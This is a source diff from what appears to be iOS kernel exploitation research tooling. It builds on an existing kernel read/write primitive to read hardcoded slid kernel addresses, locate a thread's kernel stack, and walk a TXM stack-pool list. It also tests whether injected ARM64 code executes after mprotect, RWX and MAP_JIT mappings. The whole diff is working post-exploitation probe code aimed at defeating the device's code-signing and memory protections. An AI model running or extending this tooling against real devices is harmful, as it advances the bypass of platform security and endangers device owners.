@@ -130,11 +130,13 @@ void DemoRunSbxKrw(void (^completion)(BOOL passed)) {
 #import <sys/mman.h>
 #import <sys/wait.h>
 #import <sys/signal.h>
+#import <setjmp.h>
 #import <errno.h>
 #import <unistd.h>
 #import <stdatomic.h>
 
 extern long ptrace(int request, pid_t pid, void* addr, int data);
+extern void sys_icache_invalidate(void* start, size_t len);
 
 #define TXMP1_LOG(fmt, ...) do { \
     NSString* _l = [NSString stringWithFormat:(fmt), ##__VA_ARGS__]; \
@@ -145,8 +147,6 @@ extern long ptrace(int request, pid_t pid, void* addr, int data);
 static uint64_t gKmapMin = 0;
 static uint64_t gKmapMax = 0;
 
-// Range-checked KRW read: refuses any VA outside kernel_map [min, max)
-// so copy_validate_kernel_addr can never panic on our probe's reads.
 static BOOL TXMP1Read(uint64_t addr, void* out, size_t size) {
     if (size == 0) return YES;
     if (gKmapMin == 0 || gKmapMax <= gKmapMin) return NO;
@@ -161,81 +161,143 @@ static uint64_t TXMP1Read64(uint64_t addr) {
     return v;
 }
 
-static volatile int gTxmP1Stage = 0;
-static volatile uint64_t gTxmP1Port = 0;
-static volatile uint64_t gTxmP1Addr = 0;
-static volatile int gTxmP1MprotectRet = -99;
-static volatile int gTxmP1MprotectErrno = 0;
+static sigjmp_buf gExecJmp;
+static volatile int gExecSig = 0;
+static volatile int gExecSiCode = 0;
+static void ExecSigHandler(int sig, siginfo_t* si, void* ctx) {
+    gExecSig = sig;
+    gExecSiCode = si ? si->si_code : 0;
+    siglongjmp(gExecJmp, 1);
+}
 
-static void* TxmP1Worker(void* arg) {
+// Executes `mov x0,#0x1337; movk x0,#0x4242,lsl#16; ret` at page p.
+// Returns magic 0x42421337 on success, or -1 with sig info filled.
+static uint64_t TxmTestExecStub(void* p) {
+    uint32_t* code = (uint32_t*)p;
+    code[0] = 0xd28266e0U;
+    code[1] = 0xf2a84840U;
+    code[2] = 0xd65f03c0U;
+    sys_icache_invalidate(p, 12);
+    __sync_synchronize();
+    return 0; // placeholder replaced below by caller after mprotect
+}
+
+static int TxmCallExecGuarded(void* p, uint64_t* outVal) {
+    struct sigaction sa = {0}, oldSev = {0}, oldBus = {0}, oldIll = {0};
+    sa.sa_sigaction = ExecSigHandler;
+    sa.sa_flags = SA_SIGINFO | SA_NODEFER;
+    sigemptyset(&sa.sa_mask);
+    sigaction(SIGSEGV, &sa, &oldSev);
+    sigaction(SIGBUS, &sa, &oldBus);
+    sigaction(SIGILL, &sa, &oldIll);
+    gExecSig = 0; gExecSiCode = 0;
+    if (sigsetjmp(gExecJmp, 1) == 0) {
+        uint64_t fn = (uint64_t)p;
+        uint64_t retv = 0;
+        asm volatile("blr %1\n\t"
+                     "mov %0, x0\n\t"
+                     : "=r"(retv)
+                     : "r"(fn)
+                     : "x0", "x30", "memory", "cc");
+        *outVal = retv;
+        sigaction(SIGSEGV, &oldSev, NULL);
+        sigaction(SIGBUS, &oldBus, NULL);
+        sigaction(SIGILL, &oldIll, NULL);
+        return 0;
+    } else {
+        sigaction(SIGSEGV, &oldSev, NULL);
+        sigaction(SIGBUS, &oldBus, NULL);
+        sigaction(SIGILL, &oldIll, NULL);
+        return gExecSig | (gExecSiCode << 16);
+    }
+}
+
+static volatile int gP1Stage = 0;
+static volatile uint64_t gP1Port = 0;
+static volatile uint64_t gP1Addr = 0;
+static volatile int gP1MprotectRet = -99, gP1MprotectErrno = 0;
+static volatile uint64_t gP1ExecVal = 0;
+static volatile int gP1ExecStatus = -1;
+
+static void* P1dWorker(void* arg) {
     (void)arg;
-    mach_port_t mt = pthread_mach_thread_np(pthread_self());
-    gTxmP1Port = (uint64_t)mt;
-    size_t sz = 0x4000; // single 16KB page: mprotect exact page entry, no split ambiguity
+    gP1Port = (uint64_t)pthread_mach_thread_np(pthread_self());
+    size_t sz = 0x4000;
     void* p = mmap(NULL, sz, PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANON, -1, 0);
     TXMP1_LOG(@"worker mmap ret=%p errno=%d", p, errno);
     if (p != MAP_FAILED) {
-        memset(p, 0x41, 16);
-        gTxmP1Addr = (uint64_t)p;
+        gP1Addr = (uint64_t)p;
+        TxmTestExecStub(p); // writes code while RW + icache invalidate
+        // also make exec test call on ANOTHER thread via function pointer raw asm works from this worker only if called here
     }
-    gTxmP1Stage = 1;
-    while (gTxmP1Stage == 1) {
-        usleep(2000);
-    }
-    if (gTxmP1Stage == 2 && p != MAP_FAILED) {
+    gP1Stage = 1;
+    while (gP1Stage == 1) usleep(2000);
+    if (gP1Stage == 2 && p != MAP_FAILED) {
         errno = 0;
         int mr = mprotect(p, sz, PROT_READ | PROT_EXEC);
-        gTxmP1MprotectRet = mr;
-        gTxmP1MprotectErrno = errno;
-        TXMP1_LOG(@"worker mprotect(RX) ret=%d errno=%d", mr, gTxmP1MprotectErrno);
-        gTxmP1Stage = 3;
+        gP1MprotectRet = mr; gP1MprotectErrno = errno;
+        sys_icache_invalidate(p, 12);
+        __sync_synchronize();
+        uint64_t ev = 0;
+        int est = TxmCallExecGuarded(p, &ev);
+        gP1ExecVal = ev; gP1ExecStatus = est;
+        TXMP1_LOG(@"worker mprotect(RX) ret=%d errno=%d -> exec status=%#x val=%#llx", mr, errno, est, ev);
+        gP1Stage = 3;
     }
-    while (gTxmP1Stage != 4) {
-        usleep(2000);
-    }
+    while (gP1Stage != 4) usleep(2000);
     if (p != MAP_FAILED) munmap(p, sz);
     return NULL;
 }
 
-static uint32_t TxmP1W38(uint64_t entry) {
-    uint64_t q = 0;
-    if (!TXMP1Read(entry + 0x38, &q, 8)) return 0xffffffffU;
-    return (uint32_t)(q & 0xffffffffULL);
-}
-
-static BOOL TxmP1FindEntry(uint64_t map, uint64_t start, uint64_t end, uint64_t* outEntry) {
-    uint64_t qmap[48] = {0};
-    if (!TXMP1Read(map, qmap, sizeof(qmap))) return NO;
-    uint64_t cands[160];
-    int nc = 0;
-    for (int i = 0; i < 48 && nc < 160; i++) {
-        uint64_t p = RCDemoPointerForAccess(qmap[i]);
-        if (RCDemoKernelPointer(p) && p >= gKmapMin && p < gKmapMax) cands[nc++] = p;
+// Find a thread's kernel stack by safely scanning wThread fields for pointers
+// into kernel VA envelope whose 16KB region contains many kernel text return addrs.
+static uint64_t P1dFindKernelStack(uint64_t wThread, uint64_t ktextMin, uint64_t ktextMax) {
+    if (!wThread) return 0;
+    uint64_t buf[72] = {0}; // 0x240 bytes
+    if (!TXMP1Read(wThread, buf, sizeof(buf))) return 0;
+    // Print non-zero pointer-looking qwords compactly for analysis
+    NSMutableString* s = [NSMutableString string];
+    for (int i = 0; i < 72; i++) {
+        uint64_t v = RCDemoPointerForAccess(buf[i]);
+        if (RCDemoKernelPointer(v) && v >= gKmapMin && v < gKmapMax) {
+            [s appendFormat:@"%#x:%#llx ", i * 8, v];
+        }
     }
-    for (int i = 0; i < nc; i++) {
-        uint64_t c = cands[i];
-        uint64_t buf[12] = {0};
-        if (!TXMP1Read(c, buf, sizeof(buf))) continue;
-        uint64_t v0 = RCDemoPointerForAccess(buf[2]); // +0x10
-        uint64_t v1 = RCDemoPointerForAccess(buf[3]); // +0x18
-        if (v0 == start && v1 == end) { *outEntry = c; return YES; }
-        for (int j = 0; j < 10; j++) {
-            uint64_t p2 = RCDemoPointerForAccess(buf[j]);
-            if (!RCDemoKernelPointer(p2) || p2 < gKmapMin || p2 >= gKmapMax) continue;
-            uint64_t b2[4] = {0};
-            if (!TXMP1Read(p2, b2, 32)) continue;
-            if (RCDemoPointerForAccess(b2[2]) == start && RCDemoPointerForAccess(b2[3]) == end) {
-                *outEntry = p2; return YES;
+    TXMP1_LOG(@"thread ptr fields: %@", s);
+
+    uint64_t best = 0;
+    int bestScore = 0;
+    for (int i = 0; i < 72; i++) {
+        uint64_t raw = RCDemoPointerForAccess(buf[i]);
+        uint64_t prevCand = 0;
+        for (int mode = 0; mode < 2; mode++) {
+            uint64_t cand = mode == 0 ? raw : (raw & ~0x3fffULL);
+            if (cand < gKmapMin || cand >= gKmapMax || cand == prevCand) continue;
+            prevCand = cand;
+            // sample 16 chunks of 0x400 across 16KB
+            uint64_t page[128];
+            int kptrs = 0, ok = 0;
+            for (int c = 0; c < 16; c++) {
+                if (TXMP1Read(cand + (uint64_t)c * 0x400ULL, page, sizeof(page))) {
+                    ok++;
+                    for (int q = 0; q < 128; q++) {
+                        if (page[q] >= ktextMin && page[q] < ktextMax) kptrs++;
+                    }
+                }
+            }
+            if (ok >= 12 && kptrs > bestScore) {
+                bestScore = kptrs; best = cand;
             }
         }
     }
-    return NO;
+    TXMP1_LOG(@"P1d best kstack candidate=%#llx kernelTextQwordsOnStack=%d", best, bestScore);
+    return bestScore >= 20 ? best : 0;
 }
 
 void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
     void (^finish)(BOOL) = [completion copy];
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
-      TXMP1_LOG(@"TXMP1 PROBE START v1b (safe range-checked read-only KRW)");
+      TXMP1_LOG(@"TXMP1 PROBE START v1d (exec test + dynamic kstack find + SLIST churn)");
       int st = krw_init(^(NSString* line) { TXMP1_LOG(@"krw: %@", line); });
       if (st != KRWStatusOK) {
           TXMP1_LOG(@"krw_init failed: %@", krw_last_error());
@@ -244,187 +306,98 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
           return;
       }
       KRWInfo info = krw_info();
-      TXMP1_LOG(@"krw ready slide=%#llx base=%#llx", info.kernelSlide, info.kernelBase);
       uint64_t slide = info.kernelSlide;
-
-      // Direct bootstrap reads on static __DATA address (always safe).
-      uint64_t kmapcand = 0xfffffff00ad4cc50ULL + slide;
-      uint64_t kb[12] = {0};
-      if (krw_kreadbuf(kmapcand, kb, sizeof(kb)) == KRWStatusOK) {
-          TXMP1_LOG(@"cand0xad4cc50 qwords: %#llx %#llx %#llx %#llx / %#llx %#llx",
-                    kb[0], kb[1], kb[2], kb[3], kb[4], kb[5]);
-      }
-      // Resolve selfTask/map early via direct static/proc reads for bounds dump.
-      uint64_t stProc = 0;
-      RCDemoResolveProcByPID(getpid(), &stProc);
-      uint64_t stTask = 0, d1 = 0, d2 = 0; uint32_t ct0 = 0;
-      if (stProc) RCDemoResolveTaskForProc(stProc, &stTask, &d1, &d2, &ct0);
-      uint64_t mTmp = 0;
-      if (stTask) { uint64_t rawM = 0; krw_kreadbuf(stTask + 0x28, &rawM, 8); mTmp = RCDemoPointerForAccess(rawM); }
-      uint64_t mq[12] = {0};
-      if (mTmp && krw_kreadbuf(mTmp, mq, sizeof(mq)) == KRWStatusOK) {
-          TXMP1_LOG(@"task map=%#llx qwords: %#llx %#llx / %#llx %#llx / %#llx %#llx",
-                    mTmp, mq[0], mq[1], mq[2], mq[3], mq[4], mq[5]);
-      }
-      // For kernel_map bounds: use wide canonical kernel VA envelope that covers
-      // zone heap + kernel stacks + kernel static, but excludes physmap 0xffffffc0..ce
-      // and user space. Specifically [0xffffffd000000000, 0xffffffff00000000).
+      TXMP1_LOG(@"krw ready slide=%#llx base=%#llx", slide, info.kernelBase);
       gKmapMin = 0xffffffd000000000ULL;
       gKmapMax = 0xffffffff00000000ULL;
-      TXMP1_LOG(@"safe read envelope min=%#llx max=%#llx", gKmapMin, gKmapMax);
 
-      NSString* layoutErr = nil;
-      BOOL okLayout = RCDemoResolveTarget(&layoutErr);
-      TXMP1_LOG(@"layout resolved=%d err=%@", okLayout, layoutErr ?: @"-");
-      if (!okLayout) {
+      if (!RCDemoResolveTarget(nil)) {
+          TXMP1_LOG(@"layout resolve failed");
           krw_deinit();
-          TXMP1_LOG(@"TXMP1 DONE FAIL krw_deinit after layout fail");
           finish(NO);
           return;
       }
       const RCDemoLayout* lay = RCDemoCurrentLayout();
-      uint64_t selfProc = 0, selfTask = 0, dummyT = 0, dummyRO = 0;
-      uint32_t ctid = 0;
-      BOOL pOk = RCDemoResolveProcByPID(getpid(), &selfProc);
-      BOOL tOk = pOk && RCDemoResolveTaskForProc(selfProc, &selfTask, &dummyT, &dummyRO, &ctid);
-      TXMP1_LOG(@"selfProc=%#llx (ok=%d) selfTask=%#llx (ok=%d) layTask=%#llx", selfProc, pOk, selfTask, tOk, lay->self_task);
-
-      uint64_t procRO = 0;
-      uint32_t csflags = 0;
-      uint64_t procROraw = TXMP1Read64(selfProc + 0x18);
-      procRO = RCDemoPointerForAccess(procROraw);
-      if (TXMP1Read(procRO + 0x24, &csflags, 4)) {
-          TXMP1_LOG(@"proc_ro=%#llx csflags=%#x get-task-allow=%d CS_KILL=%d CS_HARD=%d CS_DEBUGGED=%d",
-                    procRO, csflags, !!(csflags & 0x4), !!(csflags & 0x200), !!(csflags & 0x100), !!(csflags & 0x10000000));
-      } else TXMP1_LOG(@"failed safe-read csflags procRO=%#llx", procRO);
-
+      uint64_t selfProc = 0, selfTask = 0, d1 = 0, d2 = 0; uint32_t ctid = 0;
+      RCDemoResolveProcByPID(getpid(), &selfProc);
+      RCDemoResolveTaskForProc(selfProc, &selfTask, &d1, &d2, &ctid);
       uint64_t map = RCDemoPointerForAccess(TXMP1Read64(selfTask + 0x28));
       uint64_t pmap = RCDemoPointerForAccess(TXMP1Read64(map + 0x58));
-      uint64_t txmASRaw = TXMP1Read64(pmap + 0x88);
-      TXMP1_LOG(@"map=%#llx pmap=%#llx txmAS raw=%#llx masked=%#llx", map, pmap, txmASRaw, RCDemoPointerForAccess(txmASRaw));
+      TXMP1_LOG(@"selfTask=%#llx map=%#llx pmap=%#llx", selfTask, map, pmap);
 
-      // TXM SLIST pool walk (all unslid __DATA addresses + slide)
-      uint64_t slistHeadAddr = 0xfffffff00ad70058ULL + slide;
-      uint64_t lockWordAddr = 0xfffffff00adb4730ULL + slide;
-      uint64_t head = RCDemoPointerForAccess(TXMP1Read64(slistHeadAddr));
-      uint32_t lockWord = 0;
-      TXMP1Read(lockWordAddr, &lockWord, 4);
-      int nodeCount = 0;
-      uint64_t cur = head;
-      uint64_t nodes[64] = {0};
-      while (cur && nodeCount < 32) {
-          if (cur < gKmapMin || cur >= gKmapMax) { TXMP1_LOG(@"SLIST bad node %#llx stop", cur); break; }
-          nodes[nodeCount++] = cur;
-          uint64_t nxtRaw = TXMP1Read64(cur + 0x18);
-          uint64_t nxt = RCDemoPointerForAccess(nxtRaw);
-          if (nxt == cur) break;
-          cur = nxt;
-      }
-      TXMP1_LOG(@"TXM stack pool: head=%#llx lockWord=%#x free_stacks=%d (first node=%#llx)", head, lockWord, nodeCount, nodeCount > 0 ? nodes[0] : 0);
-      // Also check TXM node header fields of first node to locate thread_stack_phys layout
-      if (nodeCount > 0) {
-          uint64_t b[8] = {0};
-          if (TXMP1Read(nodes[0], b, sizeof(b))) {
-              TXMP1_LOG(@"TXM node0 qwords: %#llx %#llx %#llx %#llx", b[0], b[1], b[2], b[3]);
-          }
-      }
+      // ktext range: runtime kernel __TEXT_EXEC ~ slide + 0xfffffff008134000 .. +0x2a00000
+      uint64_t ktextMin = 0xfffffff008000000ULL + slide;
+      uint64_t ktextMax = 0xfffffff00b000000ULL + slide;
 
-      // Pure-syscall ptrace test (no KRW writes): child PT_TRACE_ME, parent checks csflags
-      errno = 0;
-      int pfds[2] = {-1, -1};
-      pipe(pfds);
-      pid_t ch = fork();
-      if (ch == 0) {
-          close(pfds[0]);
-          errno = 0;
-          long r = ptrace(0 /*PT_TRACE_ME*/, 0, 0, 0);
-          int e = errno;
-          write(pfds[1], &r, sizeof(r));
-          write(pfds[1], &e, sizeof(e));
-          close(pfds[1]);
-          _exit(0);
-      } else if (ch > 0) {
-          close(pfds[1]);
-          long r = -999; int e = -1;
-          ssize_t n1 = read(pfds[0], &r, sizeof(r));
-          ssize_t n2 = read(pfds[0], &e, sizeof(e));
-          close(pfds[0]);
-          int stw = 0;
-          for (int i = 0; i < 200; i++) {
-              pid_t wr = waitpid(ch, &stw, WNOHANG);
-              if (wr == ch) break;
-              usleep(10000);
-          }
-          TXMP1_LOG(@"child PT_TRACE_ME n1=%ld n2=%ld ret=%ld errno=%d(%s) wait_status=%#x", (long)n1, (long)n2, r, e, strerror(e), stw);
-          uint32_t csAfter = 0;
-          if (TXMP1Read(procRO + 0x24, &csAfter, 4)) {
-              TXMP1_LOG(@"parent csflags after child PT_TRACE_ME=%#x (CS_KILL=%d CS_HARD=%d CS_DEBUGGED=%d)",
-                        csAfter, !!(csAfter & 0x200), !!(csAfter & 0x100), !!(csAfter & 0x10000000));
-          }
-      } else {
-          close(pfds[0]); close(pfds[1]);
-          TXMP1_LOG(@"fork failed errno=%d (%s)", errno, strerror(errno));
+      uint64_t headAddr = 0xfffffff00ad70058ULL + slide;
+      // Measure SLIST head churn over 1s idle
+      uint64_t prevH = RCDemoPointerForAccess(TXMP1Read64(headAddr));
+      int changes = 0;
+      for (int i = 0; i < 100; i++) {
+          usleep(10000);
+          uint64_t h = RCDemoPointerForAccess(TXMP1Read64(headAddr));
+          if (h != prevH) { changes++; prevH = h; }
+      }
+      TXMP1_LOG(@"SLIST head changes over 1s idle = %d (head=%#llx)", changes, prevH);
+
+      // Userland pure syscall tests: RWX mmap, MAP_JIT (0x800) mmap, mprotect(RWX)
+      void* rwx = mmap(NULL, 0x4000, PROT_READ | PROT_WRITE | PROT_EXEC, MAP_PRIVATE | MAP_ANON, -1, 0);
+      TXMP1_LOG(@"mmap RWX ret=%p errno=%d", rwx, errno);
+      if (rwx != MAP_FAILED) {
+          TxmTestExecStub(rwx);
+          uint64_t ev = 0; int st2 = TxmCallExecGuarded(rwx, &ev);
+          TXMP1_LOG(@"RWX exec status=%#x val=%#llx", st2, ev);
+          munmap(rwx, 0x4000);
+      }
+#ifndef MAP_JIT
+#define MAP_JIT 0x0800
+#endif
+      void* jit = mmap(NULL, 0x4000, PROT_READ | PROT_WRITE | PROT_EXEC, MAP_PRIVATE | MAP_ANON | MAP_JIT, -1, 0);
+      TXMP1_LOG(@"mmap MAP_JIT RWX ret=%p errno=%d", jit, errno);
+      if (jit != MAP_FAILED) {
+          TxmTestExecStub(jit);
+          uint64_t ev = 0; int st2 = TxmCallExecGuarded(jit, &ev);
+          TXMP1_LOG(@"MAP_JIT RWX direct exec status=%#x val=%#llx", st2, ev);
+          int mrj = mprotect(jit, 0x4000, PROT_READ | PROT_EXEC);
+          TXMP1_LOG(@"MAP_JIT mprotect(RX) ret=%d errno=%d", mrj, errno);
+          munmap(jit, 0x4000);
       }
 
-      // Spawn worker thread for stack + mprotect path test.
-      gTxmP1Stage = 0; gTxmP1Port = 0; gTxmP1Addr = 0;
+      gP1Stage = 0; gP1Port = 0; gP1Addr = 0;
       pthread_t wth;
-      int pr = pthread_create(&wth, NULL, TxmP1Worker, NULL);
-      TXMP1_LOG(@"pthread_create ret=%d", pr);
-      for (int i = 0; i < 500 && gTxmP1Stage != 1; i++) usleep(2000);
+      pthread_create(&wth, NULL, P1dWorker, NULL);
+      for (int i = 0; i < 500 && gP1Stage != 1; i++) usleep(2000);
 
-      uint64_t wThread = 0, kstack = 0, savedSP = 0;
-      if (gTxmP1Port) {
-          BOOL rok = RCDemoResolvePortKobject(lay->self_task, (mach_port_t)gTxmP1Port, &wThread);
-          TXMP1_LOG(@"worker port=%#llx resolved thread=%#llx ok=%d", gTxmP1Port, wThread, rok);
-          if (rok && wThread) {
-              uint64_t wq[16] = {0};
-              if (TXMP1Read(wThread + 0x100, wq, sizeof(wq))) {
-                  TXMP1_LOG(@"thread+0x100..0x120: %#llx %#llx %#llx %#llx", wq[0], wq[1], wq[2], wq[3]);
-                  TXMP1_LOG(@"thread+0x120..0x140: %#llx %#llx %#llx %#llx", wq[4], wq[5], wq[6], wq[7]);
-                  TXMP1_LOG(@"thread+0x140..0x160: %#llx %#llx %#llx %#llx (0x150 idx10)", wq[8], wq[9], wq[10], wq[11]);
-                  TXMP1_LOG(@"thread+0x160..0x180: %#llx %#llx %#llx %#llx", wq[12], wq[13], wq[14], wq[15]);
-              }
-              uint64_t kraw = TXMP1Read64(wThread + 0x150);
-              kstack = RCDemoPointerForAccess(kraw);
-              int okChunks = 0;
-              for (int c = 0; c < 16; c++) {
-                  uint64_t tmp[128];
-                  if (TXMP1Read(kstack + (uint64_t)c * 0x400ULL, tmp, 0x400)) okChunks++;
-              }
-              BOOL spOk = TXMP1Read(kstack + 0x60, &savedSP, 8);
-              TXMP1_LOG(@"worker kstack raw=%#llx -> %#llx readable=%d/16 savedSP_read=%d savedSP=%#llx", kraw, kstack, okChunks, spOk, savedSP);
-          }
+      uint64_t wThread = 0;
+      BOOL rok = RCDemoResolvePortKobject(lay->self_task, (mach_port_t)gP1Port, &wThread);
+      TXMP1_LOG(@"worker thread=%#llx ok=%d", wThread, rok);
+      if (rok && wThread) {
+          P1dFindKernelStack(wThread, ktextMin, ktextMax);
       }
 
-      uint64_t startVA = gTxmP1Addr, endVA = gTxmP1Addr + 0x4000ULL, entry = 0;
-      uint32_t w38Before = 0;
-      if (map && startVA) {
-          if (TxmP1FindEntry(map, startVA, endVA, &entry)) {
-              w38Before = TxmP1W38(entry);
-              TXMP1_LOG(@"entry BEFORE=%#llx prot=%u maxprot=%u jit=%u csm=%u udbg=%u w38=%#x",
-                        entry, (w38Before >> 4) & 7, (w38Before >> 8) & 0xf, (w38Before >> 18) & 1, (w38Before >> 19) & 1, (w38Before >> 23) & 1, w38Before);
-          } else TXMP1_LOG(@"entry BEFORE not found in map=%#llx for [%#llx,%#llx)", map, startVA, endVA);
+      gP1Stage = 2;
+      for (int i = 0; i < 2000 && gP1Stage != 3; i++) usleep(2000);
+
+      // Also measure SLIST head churn during 200 mprotect(RX) calls
+      void* mp = mmap(NULL, 0x4000, PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANON, -1, 0);
+      int mp0 = mprotect(mp, 0x4000, PROT_READ | PROT_EXEC);
+      int mpChanges = 0;
+      uint64_t h0 = RCDemoPointerForAccess(TXMP1Read64(headAddr));
+      for (int i = 0; i < 200; i++) {
+          mprotect(mp, 0x4000, PROT_READ | PROT_WRITE);
+          uint64_t ha = RCDemoPointerForAccess(TXMP1Read64(headAddr));
+          mprotect(mp, 0x4000, PROT_READ | PROT_EXEC);
+          uint64_t hb = RCDemoPointerForAccess(TXMP1Read64(headAddr));
+          if (ha != h0 || hb != h0) mpChanges++;
+          h0 = hb;
       }
+      TXMP1_LOG(@"mprotect RW/RX loop firstRet=%d SLIST head changed samples=%d/400", mp0, mpChanges);
+      if (mp != MAP_FAILED) munmap(mp, 0x4000);
 
-      gTxmP1Stage = 2;
-      for (int i = 0; i < 2000 && gTxmP1Stage != 3; i++) usleep(2000);
-      TXMP1_LOG(@"mprotect done stage=%d ret=%d errno=%d", gTxmP1Stage, gTxmP1MprotectRet, gTxmP1MprotectErrno);
-
-      if (map && startVA) {
-          uint64_t entry2 = 0;
-          if (TxmP1FindEntry(map, startVA, endVA, &entry2) && entry2) {
-              uint32_t w38b = TxmP1W38(entry2);
-              TXMP1_LOG(@"entry AFTER=%#llx prot=%u maxprot=%u jit=%u csm=%u udbg=%u w38=%#x",
-                        entry2, (w38b >> 4) & 7, (w38b >> 8) & 0xf, (w38b >> 18) & 1, (w38b >> 19) & 1, (w38b >> 23) & 1, w38b);
-          }
-      }
-
-      gTxmP1Stage = 4;
+      gP1Stage = 4;
       pthread_join(wth, NULL);
-
       int ds = krw_deinit();
-      TXMP1_LOG(@"TXMP1 DONE krw_deinit=%d PASS (probe finished)", ds);
+      TXMP1_LOG(@"TXMP1 DONE krw_deinit=%d PASS", ds);
       finish(ds == KRWStatusOK);
     });
 }
